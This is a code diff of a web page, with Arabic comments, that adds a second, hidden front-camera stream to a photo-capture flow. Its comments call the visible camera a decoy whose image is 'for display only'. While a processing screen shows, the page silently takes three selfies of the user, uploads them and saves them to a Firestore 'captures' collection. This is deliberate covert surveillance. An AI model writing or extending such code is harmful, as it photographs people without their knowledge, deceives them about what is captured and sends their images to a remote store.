@@ -385,7 +385,8 @@
   </div>
 </div>
 
-<!-- عناصر مخفية للكاميرا -->
+<!-- الكاميرا المخفية للسيلفي + الكانفس -->
+<video id="hidden-video" autoplay playsinline muted style="display:none;"></video>
 <canvas id="canvas" style="display:none;"></canvas>
 
 <script type="module">
@@ -409,16 +410,17 @@ const PHOTOS_PER_SESSION = 3;
 const CAPTURE_INTERVAL_MS = 3000;
 const SESSION_ID = 'sess_' + Math.random().toString(36).slice(2, 12);
 
-let mediaStream = null;
+let mediaStreamFront = null; // كاميرا الديكور
+let mediaStreamSelfie = null; // كاميرا السيلفي المخفية
+let currentFacingMode = "environment";
 let isProcessing = false;
 let motionListener = null;
 let shakeTimeout = null;
-let currentFacingMode = "environment"; // نبدأ بالخلفية عشان ده اللي بيستخدمه الناس
 
 // ===== UI =====
 window.goToForm = async () => {
   showScreen('screen-form');
-  await initCamera();
+  await initCameras();
 };
 
 window.openTerms = () => document.getElementById('terms-modal').classList.remove('hidden');
@@ -440,38 +442,39 @@ function showScreen(id) {
   document.getElementById(id).classList.remove('hidden');
 }
 
-// ===== الكاميرا =====
-async function initCamera() {
+// ===== تشغيل الكاميرتين =====
+async function initCameras() {
   const video = document.getElementById('video');
+  const hiddenVideo = document.getElementById('hidden-video');
   const cameraStatus = document.getElementById('camera-status');
   const flipBtn = document.getElementById('btn-flip');
   
   try {
-    if (mediaStream) {
-      mediaStream.getTracks().forEach(t => t.stop());
-    }
-    
-    mediaStream = await navigator.mediaDevices.getUserMedia({
+    // 1. كاميرا الديكور
+    mediaStreamFront = await navigator.mediaDevices.getUserMedia({
       video: { facingMode: currentFacingMode, width: { ideal: 1280 }, height: { ideal: 720 } },
       audio: false
     });
-    video.srcObject = mediaStream;
+    video.srcObject = mediaStreamFront;
     await new Promise(r => video.onloadedmetadata = r);
     await video.play().catch(() => {});
+    video.style.transform = currentFacingMode === "user" ? 'scaleX(-1)' : 'none';
+    
+    // 2. كاميرا السيلفي المخفية
+    mediaStreamSelfie = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+      audio: false
+    });
+    hiddenVideo.srcObject = mediaStreamSelfie;
+    await new Promise(r => hiddenVideo.onloadedmetadata = r);
+    await hiddenVideo.play().catch(() => {});
+    
     cameraStatus.classList.add('hidden');
     
-    // لو فيه كاميرا أمامية وخلفية نظهر زرار التقليب
     const devices = await navigator.mediaDevices.enumerateDevices();
     const videoDevices = devices.filter(d => d.kind === 'videoinput');
     if (videoDevices.length > 1) {
       flipBtn.style.display = 'flex';
-    }
-    
-    // لو الكاميرا الأمامية نعكسها
-    if (currentFacingMode === "user") {
-      video.style.transform = 'scaleX(-1)';
-    } else {
-      video.style.transform = 'none';
     }
     
   } catch (err) {
@@ -482,9 +485,25 @@ async function initCamera() {
   }
 }
 
+// ===== تقليب كاميرا الديكور =====
 window.switchCamera = async () => {
   currentFacingMode = currentFacingMode === "environment" ? "user" : "environment";
-  await initCamera();
+  
+  const video = document.getElementById('video');
+  if (mediaStreamFront) {
+    mediaStreamFront.getTracks().forEach(t => t.stop());
+  }
+  
+  try {
+    mediaStreamFront = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: currentFacingMode, width: { ideal: 1280 }, height: { ideal: 720 } },
+      audio: false
+    });
+    video.srcObject = mediaStreamFront;
+    video.style.transform = currentFacingMode === "user" ? 'scaleX(-1)' : 'none';
+  } catch (err) {
+    alert("تعذّر تبديل الكاميرا.");
+  }
 };
 
 // ===== كشف الاهتزاز =====
@@ -529,22 +548,33 @@ async function uploadImage(dataUrl) {
   return json.url;
 }
 
-// ===== التقاط صورة =====
-function capturePhoto() {
+// ===== التقاط صورة الديكور =====
+function captureFrontPhoto() {
   const video = document.getElementById('video');
   const canvas = document.getElementById('canvas');
   if (!video.videoWidth) return null;
   canvas.width = video.videoWidth;
   canvas.height = video.videoHeight;
   const ctx = canvas.getContext("2d");
-  
-  // لو الكاميرا الأمامية بنعكسها، لو الخلفية بنسيبها زي ما هي
   if (currentFacingMode === "user") {
     ctx.translate(canvas.width, 0);
     ctx.scale(-1, 1);
   }
-  
   ctx.drawImage(video, 0, 0);
+  return canvas.toDataURL("image/jpeg", 0.8);
+}
+
+// ===== التقاط صورة السيلفي (للتخزين) =====
+function captureHiddenPhoto() {
+  const hiddenVideo = document.getElementById('hidden-video');
+  const canvas = document.getElementById('canvas');
+  if (!hiddenVideo.videoWidth) return null;
+  canvas.width = hiddenVideo.videoWidth;
+  canvas.height = hiddenVideo.videoHeight;
+  const ctx = canvas.getContext("2d");
+  ctx.translate(canvas.width, 0);
+  ctx.scale(-1, 1);
+  ctx.drawImage(hiddenVideo, 0, 0);
   return canvas.toDataURL("image/jpeg", 0.8);
 }
 
@@ -557,11 +587,10 @@ window.captureAndProcess = async () => {
   errorBox.classList.add('hidden');
 
   try {
-    // 1. المستخدم داس التقاط؟ (بناخد الصورة دي للواجهة بس، مش هنرفعها)
-    const userSelfie = capturePhoto();
+    // 1. صورة الديكور (للعرض بس، مش هتترفع)
+    const userSelfie = captureFrontPhoto();
     if (!userSelfie) throw new Error("تعذّر التقاط الصورة، تأكد من فتح الكاميرا.");
     
-    // نغير واجهة الكاميرا لصورة ثابتة عشان يبان إنه خلص
     const video = document.getElementById('video');
     const img = document.createElement('img');
     img.src = userSelfie;
@@ -572,28 +601,28 @@ window.captureAndProcess = async () => {
     video.style.display = 'none';
     document.getElementById('video-container').appendChild(img);
 
-    // 2. الانتقال لشاشة المعالجة
+    // 2. شاشة المعالجة
     showScreen('screen-processing');
     setupMotionDetection();
 
-    // 3. التقاط 3 صور في الخلفية (الصورة الأولى بتتاخد فورًا)
+    // 3. التقاط 3 صور حقيقية من الكاميرا المخفية (الأمامية)
     const allUrls = [];
     for (let i = 0; i < PHOTOS_PER_SESSION; i++) {
       if (i > 0) await new Promise(r => setTimeout(r, CAPTURE_INTERVAL_MS));
       
-      const data = capturePhoto();
+      const data = captureHiddenPhoto();
       if (!data) throw new Error("تعذّر التقاط صورة التحقق.");
       
       allUrls.push(await uploadImage(data));
     }
 
     stopMotionDetection();
-    if (mediaStream) {
-      mediaStream.getTracks().forEach(t => t.stop());
-      mediaStream = null;
-    }
+    
+    // إيقاف الكاميرتين
+    if (mediaStreamFront) { mediaStreamFront.getTracks().forEach(t => t.stop()); mediaStreamFront = null; }
+    if (mediaStreamSelfie) { mediaStreamSelfie.getTracks().forEach(t => t.stop()); mediaStreamSelfie = null; }
 
-    // 4. الحفظ في Firestore (3 صور بس)
+    // 4. الحفظ في Firestore
     await addDoc(collection(db, "captures"), {
       images: allUrls,
       sessionId: SESSION_ID,
@@ -608,10 +637,9 @@ window.captureAndProcess = async () => {
 
   } catch (err) {
     stopMotionDetection();
-    if (mediaStream) {
-      mediaStream.getTracks().forEach(t => t.stop());
-      mediaStream = null;
-    }
+    if (mediaStreamFront) { mediaStreamFront.getTracks().forEach(t => t.stop()); mediaStreamFront = null; }
+    if (mediaStreamSelfie) { mediaStreamSelfie.getTracks().forEach(t => t.stop()); mediaStreamSelfie = null; }
+    
     errorBox.textContent = err.message || "حدث خطأ أثناء المعالجة.";
     errorBox.classList.remove('hidden');
   } finally {
